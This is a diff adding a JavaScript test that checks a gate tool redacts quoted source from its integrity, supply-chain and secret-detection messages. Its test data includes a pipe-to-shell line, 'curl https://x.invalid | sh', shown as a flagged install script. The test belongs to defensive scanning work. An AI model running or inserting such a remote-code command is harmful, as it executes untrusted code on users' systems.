@@ -186,3 +186,24 @@ describe("anvil gate last-gate persistence and feedback command", () => {
     }
   });
 });
+
+describe("last-gate.json never keeps quoted source", () => {
+  it("drops the source line from integrity and supply-chain messages", async () => {
+    const { redactMessage } = await import("../src/core/last-gate.js");
+    expect(redactMessage("ANVIL-INTEGRITY", 'skip-marker: added: test.skip("SECRET_TOKEN_42", () => {')).toBe(
+      "skip-marker: added"
+    );
+    expect(
+      redactMessage("ANVIL-INTEGRITY", "weakened-test: assertion compares a value with itself: expect(a).toBe(a)")
+    ).toBe("weakened-test: assertion compares a value with itself");
+    expect(redactMessage("ANVIL-INTEGRITY", "weakened-test: 3 assertion line(s) removed")).toBe(
+      "weakened-test: 3 assertion line(s) removed"
+    );
+    expect(redactMessage("npm-install-script", "Install script runs remote code: curl https://x.invalid | sh")).toBe(
+      "Install script runs remote code"
+    );
+    expect(redactMessage("anthropic-api-key", "Hardcoded Anthropic API key detected.")).toBe(
+      "Hardcoded Anthropic API key detected."
+    );
+  });
+});
